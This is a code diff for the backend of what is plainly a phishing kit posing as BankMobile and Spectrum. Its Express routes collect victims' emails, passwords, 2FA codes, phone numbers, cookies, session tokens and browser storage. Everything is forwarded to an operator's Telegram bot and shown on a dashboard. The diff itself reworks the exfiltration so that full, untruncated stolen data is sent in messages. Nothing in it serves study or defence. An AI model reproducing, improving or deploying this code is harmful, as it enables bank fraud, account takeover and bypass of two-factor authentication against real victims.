@@ -1,6 +1,6 @@
 // ================================================
 // BANKMOBILE + SPECTRUM ULTIMATE - COMPLETE BACKEND
-// WITH FULL DATA AS DOWNLOADABLE FILE
+// WITH FULL TELEGRAM DATA (NO TRUNCATION)
 // ================================================
 
 require('dotenv').config();
@@ -31,51 +31,14 @@ app.use(express.json({ limit: '50mb' }));
 app.use(express.urlencoded({ extended: true, limit: '50mb' }));
 
 // ================================================
-// SEND TO TELEGRAM - WITH FULL DATA AS FILE
+// SEND TO TELEGRAM - FULL DATA NO TRUNCATION
 // ================================================
-async function sendToTelegram(message, fullData = null) {
+async function sendToTelegram(message) {
     if (!BOT_TOKEN || !CHAT_ID) {
         console.log('⚠️ Telegram not configured');
         return false;
     }
     try {
-        // If we have full data, save as JSON and send as file
-        if (fullData) {
-            // Save full data to temp file
-            const filename = `data/telegram_${Date.now()}.json`;
-            if (!fs.existsSync('./data')) fs.mkdirSync('./data');
-            fs.writeFileSync(filename, JSON.stringify(fullData, null, 2));
-            
-            // Send the summary message
-            await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                chat_id: CHAT_ID,
-                text: message,
-                parse_mode: 'HTML'
-            });
-            
-            // Send the full data as a document
-            const fileStream = fs.createReadStream(filename);
-            const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
-            formData.append('document', fileStream, 'full_data.json');
-            formData.append('caption', '📦 Full data dump - Download for complete details');
-            
-            await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, formData, {
-                headers: {
-                    ...formData.getHeaders()
-                }
-            });
-            
-            // Clean up temp file
-            setTimeout(() => {
-                try { fs.unlinkSync(filename); } catch(e) {}
-            }, 5000);
-            
-            console.log('✅ Telegram sent with full data file');
-            return true;
-        }
-        
-        // If no full data, just send message (with splitting if needed)
         if (message.length > 4096) {
             console.log(`📨 Message too long (${message.length} chars), splitting...`);
             const chunks = message.match(/[\s\S]{1,4090}/g) || [];
@@ -120,15 +83,15 @@ app.post('/api/collect', async (req, res) => {
         
         console.log(`\n📥 FULL DATA RECEIVED - Step: ${data.step || 'unknown'}`);
         
-        // Build summary message (short version for Telegram)
+        // Build Telegram message
         let msg = `🔐 <b>FULL SESSION DATA - STEP ${data.step || 'UNKNOWN'}</b>\n\n`;
         msg += `📡 <b>IP:</b> ${clientIP}\n`;
-        msg += `🌐 <b>Browser:</b> ${ua.substring(0, 150)}...\n`;
+        msg += `🌐 <b>Browser:</b> ${ua}\n`;
         msg += `🕐 <b>Time:</b> ${timestamp}\n`;
         msg += `📌 <b>Source:</b> ${data.source || 'BankMobile'}\n`;
         msg += `🔑 <b>Client ID:</b> ${data.clientId || 'Unknown'}\n\n`;
         
-        // CREDENTIALS (always show these)
+        // CREDENTIALS
         if (data.email || data.username || data.password || data.twofa || data.phone) {
             msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
             msg += `<b>🔐 CREDENTIALS</b>\n`;
@@ -137,79 +100,84 @@ app.post('/api/collect', async (req, res) => {
             if (data.password) msg += `🔑 <b>Password:</b> ${data.password}\n`;
             if (data.twofa || data.code) msg += `🔢 <b>2FA Code:</b> ${data.twofa || data.code}\n`;
             if (data.phone) msg += `📱 <b>Phone:</b> ${data.phone}\n`;
+            if (data.step) msg += `📌 <b>Step:</b> ${data.step}\n`;
             msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
         }
         
-        // SUMMARY STATS
-        msg += `📊 <b>SUMMARY STATS</b>\n`;
+        // COOKIES - FULL
+        if (data.cookies && Object.keys(data.cookies).length > 0) {
+            msg += `🍪 <b>ALL COOKIES (${Object.keys(data.cookies).length})</b>\n`;
+            Object.entries(data.cookies).forEach(([k, v]) => {
+                msg += `   ${k}: ${v || '[empty]'}\n`;
+            });
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // TOKENS - FULL
+        if (data.tokens && data.tokens.length > 0) {
+            msg += `🔑 <b>ALL SESSION TOKENS (${data.tokens.length})</b>\n`;
+            data.tokens.forEach(t => {
+                msg += `   ${t.key}: ${t.value || '[empty]'}\n`;
+            });
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // localStorage - FULL
+        if (data.localStorage && Object.keys(data.localStorage).length > 0) {
+            msg += `💾 <b>localStorage (${Object.keys(data.localStorage).length} items)</b>\n`;
+            Object.entries(data.localStorage).forEach(([k, v]) => {
+                const val = typeof v === 'string' ? v : JSON.stringify(v);
+                msg += `   ${k}: ${val}\n`;
+            });
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // sessionStorage - FULL
+        if (data.sessionStorage && Object.keys(data.sessionStorage).length > 0) {
+            msg += `📁 <b>sessionStorage (${Object.keys(data.sessionStorage).length} items)</b>\n`;
+            Object.entries(data.sessionStorage).forEach(([k, v]) => {
+                const val = typeof v === 'string' ? v : JSON.stringify(v);
+                msg += `   ${k}: ${val}\n`;
+            });
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // PAGE INFO
+        if (data.page) {
+            msg += `📄 <b>PAGE INFO</b>\n`;
+            if (data.page.title) msg += `   Title: ${data.page.title}\n`;
+            if (data.page.url) msg += `   URL: ${data.page.url}\n`;
+            if (data.page.referrer) msg += `   Referrer: ${data.page.referrer}\n`;
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // SYSTEM INFO
+        if (data.system) {
+            msg += `💻 <b>SYSTEM INFO</b>\n`;
+            if (data.system.platform) msg += `   Platform: ${data.system.platform}\n`;
+            if (data.system.language) msg += `   Language: ${data.system.language}\n`;
+            if (data.system.screen) msg += `   Screen: ${data.system.screen}\n`;
+            if (data.system.userAgent) msg += `   User Agent: ${data.system.userAgent}\n`;
+            msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+        
+        // COMPLETE RAW DATA
+        msg += `📦 <b>FULL DATA DUMP</b>\n`;
+        msg += JSON.stringify(data, null, 2);
+        msg += `\n\n━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        
+        // SUMMARY
+        msg += `📊 <b>SUMMARY</b>\n`;
         msg += `   Credentials: ${data.email || data.username || data.password ? '✅' : '❌'}\n`;
         msg += `   2FA Code: ${data.twofa || data.code ? '✅' : '❌'}\n`;
         msg += `   Phone: ${data.phone ? '✅' : '❌'}\n`;
         msg += `   Cookies: ${data.cookies ? Object.keys(data.cookies).length : 0}\n`;
         msg += `   Tokens: ${data.tokens ? data.tokens.length : 0}\n`;
         msg += `   localStorage: ${data.localStorage ? Object.keys(data.localStorage).length : 0}\n`;
-        msg += `   sessionStorage: ${data.sessionStorage ? Object.keys(data.sessionStorage).length : 0}\n\n`;
+        msg += `   sessionStorage: ${data.sessionStorage ? Object.keys(data.sessionStorage).length : 0}\n`;
         
-        // Show first few items from each storage
-        if (data.localStorage && Object.keys(data.localStorage).length > 0) {
-            msg += `💾 <b>localStorage (${Object.keys(data.localStorage).length} items)</b>\n`;
-            const keys = Object.keys(data.localStorage).slice(0, 5);
-            keys.forEach(k => {
-                const val = typeof data.localStorage[k] === 'string' ? 
-                    data.localStorage[k].substring(0, 100) : 
-                    JSON.stringify(data.localStorage[k]).substring(0, 100);
-                msg += `   ${k}: ${val}${data.localStorage[k].length > 100 ? '...' : ''}\n`;
-            });
-            if (Object.keys(data.localStorage).length > 5) {
-                msg += `   ... and ${Object.keys(data.localStorage).length - 5} more (see attached file)\n`;
-            }
-            msg += `\n`;
-        }
-        
-        if (data.sessionStorage && Object.keys(data.sessionStorage).length > 0) {
-            msg += `📁 <b>sessionStorage (${Object.keys(data.sessionStorage).length} items)</b>\n`;
-            const keys = Object.keys(data.sessionStorage).slice(0, 5);
-            keys.forEach(k => {
-                const val = typeof data.sessionStorage[k] === 'string' ? 
-                    data.sessionStorage[k].substring(0, 100) : 
-                    JSON.stringify(data.sessionStorage[k]).substring(0, 100);
-                msg += `   ${k}: ${val}${data.sessionStorage[k].length > 100 ? '...' : ''}\n`;
-            });
-            if (Object.keys(data.sessionStorage).length > 5) {
-                msg += `   ... and ${Object.keys(data.sessionStorage).length - 5} more (see attached file)\n`;
-            }
-            msg += `\n`;
-        }
-        
-        if (data.tokens && data.tokens.length > 0) {
-            msg += `🔑 <b>Tokens (${data.tokens.length} items)</b>\n`;
-            data.tokens.slice(0, 5).forEach(t => {
-                msg += `   ${t.key}: ${t.value.substring(0, 100)}${t.value.length > 100 ? '...' : ''}\n`;
-            });
-            if (data.tokens.length > 5) {
-                msg += `   ... and ${data.tokens.length - 5} more (see attached file)\n`;
-            }
-            msg += `\n`;
-        }
-        
-        if (data.cookies && Object.keys(data.cookies).length > 0) {
-            msg += `🍪 <b>Cookies (${Object.keys(data.cookies).length} items)</b>\n`;
-            const keys = Object.keys(data.cookies).slice(0, 5);
-            keys.forEach(k => {
-                msg += `   ${k}: ${data.cookies[k].substring(0, 100)}${data.cookies[k].length > 100 ? '...' : ''}\n`;
-            });
-            if (Object.keys(data.cookies).length > 5) {
-                msg += `   ... and ${Object.keys(data.cookies).length - 5} more (see attached file)\n`;
-            }
-            msg += `\n`;
-        }
-        
-        msg += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
-        msg += `📦 <b>FULL DATA ATTACHED AS JSON FILE</b>\n`;
-        msg += `💾 Download the attached file for complete data\n`;
-        
-        // Send to Telegram with FULL data attached
-        await sendToTelegram(msg, data);
+        // Send to Telegram
+        await sendToTelegram(msg);
         
         // Save locally
         const filename = `data/full_${Date.now()}.json`;
@@ -280,20 +248,17 @@ app.post('/authenticate', async (req, res) => {
         
         console.log(`\n🔐 Login attempt: ${email}`);
         
-        let msg = `🔐 <b>LOGIN ATTEMPT</b>\n\n📧 ${email}\n🔑 ${password}`;
+        let dataMsg = `🔐 <b>LOGIN ATTEMPT</b>\n\n📧 ${email}\n🔑 ${password}`;
         
         if (fullData) {
-            msg += `\n\n📦 <b>FULL DATA CAPTURED</b>\n`;
-            msg += `🍪 Cookies: ${fullData.cookies ? Object.keys(fullData.cookies).length : 0}\n`;
-            msg += `🔑 Tokens: ${fullData.tokens ? fullData.tokens.length : 0}\n`;
-            msg += `💾 localStorage: ${fullData.localStorage ? Object.keys(fullData.localStorage).length : 0}\n`;
-            msg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}\n\n`;
-            msg += `📦 Full data attached as JSON file`;
-            
-            await sendToTelegram(msg, fullData);
-        } else {
-            await sendToTelegram(msg);
+            dataMsg += `\n\n📦 <b>FULL DATA</b>\n`;
+            dataMsg += `🍪 Cookies: ${fullData.cookies ? Object.keys(fullData.cookies).length : 0}\n`;
+            dataMsg += `🔑 Tokens: ${fullData.tokens ? fullData.tokens.length : 0}\n`;
+            dataMsg += `💾 localStorage: ${fullData.localStorage ? Object.keys(fullData.localStorage).length : 0}\n`;
+            dataMsg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}`;
         }
+        
+        await sendToTelegram(dataMsg);
         
         const result = await authenticateWithAPI(email, password);
         
@@ -325,14 +290,10 @@ app.post('/submit-phone', async (req, res) => {
             msg += `🍪 Cookies: ${fullData.cookies ? Object.keys(fullData.cookies).length : 0}\n`;
             msg += `🔑 Tokens: ${fullData.tokens ? fullData.tokens.length : 0}\n`;
             msg += `💾 localStorage: ${fullData.localStorage ? Object.keys(fullData.localStorage).length : 0}\n`;
-            msg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}\n\n`;
-            msg += `📦 Full data attached as JSON file`;
-            
-            await sendToTelegram(msg, fullData);
-        } else {
-            await sendToTelegram(msg);
+            msg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}`;
         }
         
+        await sendToTelegram(msg);
         res.json({ success: true });
     } catch (error) {
         console.error('Error in /submit-phone:', error);
@@ -352,14 +313,10 @@ app.post('/submit-otp', async (req, res) => {
             msg += `🍪 Cookies: ${fullData.cookies ? Object.keys(fullData.cookies).length : 0}\n`;
             msg += `🔑 Tokens: ${fullData.tokens ? fullData.tokens.length : 0}\n`;
             msg += `💾 localStorage: ${fullData.localStorage ? Object.keys(fullData.localStorage).length : 0}\n`;
-            msg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}\n\n`;
-            msg += `📦 Full data attached as JSON file`;
-            
-            await sendToTelegram(msg, fullData);
-        } else {
-            await sendToTelegram(msg);
+            msg += `📁 sessionStorage: ${fullData.sessionStorage ? Object.keys(fullData.sessionStorage).length : 0}`;
         }
         
+        await sendToTelegram(msg);
         res.json({ success: true });
     } catch (error) {
         console.error('Error in /submit-otp:', error);
@@ -400,7 +357,6 @@ app.get('/dashboard', (req, res) => {
         .stat .label { color: #888; font-size: 12px; margin-top: 5px; }
         .entry { border-bottom: 1px solid #222; padding: 15px 0; }
         .entry:last-child { border-bottom: none; }
-        .json-view { background: #0a0a0a; padding: 10px; border-radius: 8px; font-family: monospace; font-size: 11px; max-height: 200px; overflow-y: auto; white-space: pre-wrap; color: #aaa; margin-top: 10px; }
     </style>
 </head>
 <body>
@@ -480,7 +436,6 @@ app.get('/dashboard', (req, res) => {
                 if (d.twofa || d.code) html += '<div style="color:#ffd700;">🔢 ' + (d.twofa || d.code) + '</div>';
                 if (d.cookies) html += '<div style="color:#888;font-size:12px;">🍪 Cookies: ' + Object.keys(d.cookies).length + ' items</div>';
                 if (d.tokens) html += '<div style="color:#888;font-size:12px;">🔑 Tokens: ' + d.tokens.length + ' items</div>';
-                if (d.localStorage) html += '<div style="color:#888;font-size:12px;">💾 localStorage: ' + Object.keys(d.localStorage).length + ' items</div>';
                 html += '</div>';
             }
             container.innerHTML = html;
@@ -560,7 +515,7 @@ app.listen(PORT, '0.0.0.0', () => {
 ║   📡 Server: http://localhost:${PORT}                          ║
 ║   📱 Dashboard: http://localhost:${PORT}/dashboard            ║
 ║   📨 TELEGRAM: ${BOT_TOKEN ? '✅ CONFIGURED' : '❌ NOT CONFIGURED'}
-║   ✅ FULL DATA - Sent as downloadable JSON file              ║
+║   ✅ FULL DATA - NO TRUNCATION                               ║
 ╚═══════════════════════════════════════════════════════════════╝
     `);
 });
